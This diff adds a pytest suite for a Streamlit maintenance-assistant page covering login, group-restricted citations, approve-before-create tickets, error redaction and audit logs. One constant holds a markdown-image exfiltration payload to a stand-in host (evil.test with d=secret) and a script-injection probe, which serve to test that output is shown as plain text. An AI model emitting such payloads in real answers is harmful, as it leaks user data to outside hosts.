@@ -1,0 +1,169 @@
+"""The Streamlit page, driven by Streamlit's AppTest with fakes for the agent, the database and the ticket service."""
+import contextlib
+import json
+import time
+from pathlib import Path
+
+import pytest
+from streamlit.testing.v1 import AppTest
+
+from MantiClone.agent import app_support, audit as audit_mod, login as login_mod
+from MantiClone.generation.schema import AnswerOut, Citation
+from MantiClone.ingest import load as load_mod
+
+APP = str(Path(__file__).parent.parent / "app.py")
+EVIL = "![x](http://evil.test/p.png?d=secret) <script>alert(1)</script> réponse"
+
+
+class SyncJob:  # same interface as the background Job, deterministic
+    def __init__(self, fn):
+        self.started, self.result, self.error = time.time(), None, None
+        try:
+            self.result = fn()
+        except Exception as e:
+            self.error = e
+        self.finished = time.time()
+
+    done = property(lambda self: True)
+
+
+class FakeConn:
+    """Returns the element only when the groups passed by the page include `maintenance`."""
+    calls = []
+
+    def execute(self, sql, params):
+        FakeConn.calls.append(params)
+        row = (5, "table_row", "TEXTE DU MANUEL", None, None) if "maintenance" in params[2] else None
+        return type("R", (), {"fetchone": lambda _: row})()
+
+
+def make_result(status="answered", eq="SAN-LAB-2000", answer=EVIL):
+    final = AnswerOut(status=status, answer=answer, uncertainties=["u"],
+                      citations=[Citation(document_id="SAN-MAN-001", page=5, element_id="AL-01")] if status == "answered" else [])
+    out = {"final": final, "equipment_id": eq, "trace": ["authz", "gate"], "llm_calls": 1, "evidence": [], "tickets": [
+        {"ticket_id": "INC-104", "status": "monitoring", "title": "Perte de chemin"}], "observations": None}
+    return {"out": out, "question": "Que signifie AL-01 ?", "elapsed": 3.0, "request_id": "r1", "prompt": "v3", "model": "m"}
+
+
+@pytest.fixture
+def env(monkeypatch, tmp_path):
+    real_store, real_audit, audit_path = login_mod.UserStore, audit_mod.AuditLog, tmp_path / "audit.jsonl"
+    store = real_store(tmp_path / "users.json", iterations=1000)
+    store.add_user("tech1", "correct-horse", ["maintenance"])
+    store.add_user("guest1", "correct-horse", ["visiteur"])
+    monkeypatch.setattr(login_mod, "UserStore", lambda: real_store(tmp_path / "users.json", iterations=1000))
+    monkeypatch.setattr(audit_mod, "AuditLog", lambda: real_audit(audit_path))
+    monkeypatch.setattr(app_support, "Job", SyncJob)
+    monkeypatch.setattr(app_support, "run_request", lambda *a, **k: make_result())
+    monkeypatch.setattr(load_mod, "connect", lambda: contextlib.nullcontext(FakeConn()))
+    created = []
+    monkeypatch.setattr(app_support, "approve_and_create_ticket",
+                        lambda **kw: created.append(kw) or {"ticket_id": "INC-200", "status": "open"})
+    FakeConn.calls = []
+    ns = type("Env", (), {})()
+    ns.created, ns.audit_path, ns.monkeypatch = created, audit_path, monkeypatch
+    ns.events = lambda: [json.loads(l)["event"] for l in audit_path.read_text(encoding="utf-8").splitlines()]
+    return ns
+
+
+def btn(at, label):
+    return next(b for b in at.button if b.label == label)
+
+
+def has_btn(at, label):
+    return any(b.label == label for b in at.button)
+
+
+def login(user="tech1", password="correct-horse"):
+    at = AppTest.from_file(APP, default_timeout=10).run()
+    at.text_input[0].set_value(user)
+    at.text_input[1].set_value(password)
+    return btn(at, "Connexion").click().run()
+
+
+def ask(at, question="Que signifie AL-01 ?"):
+    at.text_area[0].set_value(question)
+    return btn(at, "Lancer").click().run()
+
+
+def test_nothing_is_shown_before_login_and_a_wrong_password_is_refused_and_logged(env):
+    at = AppTest.from_file(APP, default_timeout=10).run()
+    assert not at.text_area and len(at.text_input) == 2
+    at = login(password="wrong-password")
+    assert at.error and not at.text_area and env.events() == ["login_failed"]
+
+
+def test_groups_come_from_the_store_not_from_a_widget(env):
+    at = login()
+    assert at.session_state["user"]["groups"] == ["maintenance"] and env.events() == ["login_ok"]
+    assert not any("maintenance" in str(o) for sb in at.selectbox for o in sb.options)
+    assert not any("maintenance" in str(t.value) and t.label != "Équipement" for t in at.text_input)
+
+
+def test_model_and_document_text_is_never_rendered_as_markdown(env):
+    at = ask(login())
+    assert any("evil.test" in t.value for t in at.text)  # shown, as plain text
+    assert not any("evil.test" in m.value or "<script>" in m.value for m in at.markdown)
+    assert at.success[0].value == "Réponse sourcée" and not at.exception
+
+
+def test_a_citation_opens_only_with_the_users_groups(env):
+    at = ask(login("tech1"))
+    assert any(t.value == "TEXTE DU MANUEL" for t in at.text) and FakeConn.calls[-1][2] == ["maintenance"]
+    at = ask(login("guest1"))
+    assert not any(t.value == "TEXTE DU MANUEL" for t in at.text)
+    assert any("Accès refusé" in t.value for t in at.text) and FakeConn.calls[-1][2] == ["visiteur"]
+
+
+def test_ticket_is_created_only_by_the_approve_click_with_the_content_shown(env):
+    at = ask(login())
+    assert env.created == [] and has_btn(at, "Préparer un ticket") and not has_btn(at, "Approuver et créer")
+    at = btn(at, "Préparer un ticket").click().run()
+    assert env.created == []
+    shown = next(t.value for t in at.text if t.value.startswith("Équipement :"))
+    assert "Titre : Alerte AL-01 sur SAN-LAB-2000" in shown and "Interventions liées : INC-104" in shown
+    at = btn(at, "Approuver et créer").click().run()
+    assert len(env.created) == 1 and env.created[0]["user_id"] == "tech1" and env.created[0]["groups"] == ["maintenance"]
+    assert env.created[0]["title"] in shown and env.created[0]["description"].splitlines()[0] in shown
+    assert "INC-200" in at.success[-1].value and not has_btn(at, "Approuver et créer") and not has_btn(at, "Préparer un ticket")
+    at.run()  # another rerun must not create a second ticket
+    assert len(env.created) == 1 and env.events() == ["login_ok", "ticket_approved", "ticket_created"]
+
+
+def test_cancel_drops_the_draft_without_creating_anything(env):
+    at = btn(ask(login()), "Préparer un ticket").click().run()
+    at = btn(at, "Annuler").click().run()
+    assert env.created == [] and has_btn(at, "Préparer un ticket") and not has_btn(at, "Approuver et créer")
+
+
+@pytest.mark.parametrize("status,eq", [("escalate", "SAN-LAB-2000"), ("insufficient_evidence", "SAN-LAB-2000"), ("answered", None)])
+def test_no_ticket_offer_without_an_answer_on_a_known_equipment(env, status, eq):
+    env.monkeypatch.setattr(app_support, "run_request", lambda *a, **k: make_result(status, eq, "plain"))
+    at = ask(login())
+    assert not has_btn(at, "Préparer un ticket") and env.created == []
+
+
+def test_a_failed_run_shows_the_error_type_only_and_is_logged(env):
+    def boom(*a, **k):
+        raise OSError("host=10.0.0.5 refused")
+
+    env.monkeypatch.setattr(app_support, "run_request", boom)
+    at = ask(login())
+    assert at.error[0].value == "Erreur : OSError" and "10.0.0.5" not in str(at.error[0].value)
+    assert "run_failed" in env.events() and "10.0.0.5" not in env.audit_path.read_text(encoding="utf-8")
+
+
+def test_the_run_is_for_the_logged_in_user_and_the_typed_equipment(env):
+    seen = {}
+    env.monkeypatch.setattr(app_support, "run_request", lambda q, user, audit, **k: seen.update(q=q, user=user, **k) or make_result())
+    at = login()
+    at.text_input[0].set_value("SAN-LAB-2000")
+    ask(at, " Question ? ")
+    assert seen["q"] == "Question ?" and seen["user"]["id"] == "tech1" and seen["user"]["groups"] == ["maintenance"]
+    assert seen["equipment_id"] == "SAN-LAB-2000" and seen["image"] is None
+
+
+def test_logout_forgets_the_user_and_the_result(env):
+    at = ask(login())
+    at = btn(at, "Déconnexion").click().run()
+    assert not at.text_area and "user" not in at.session_state
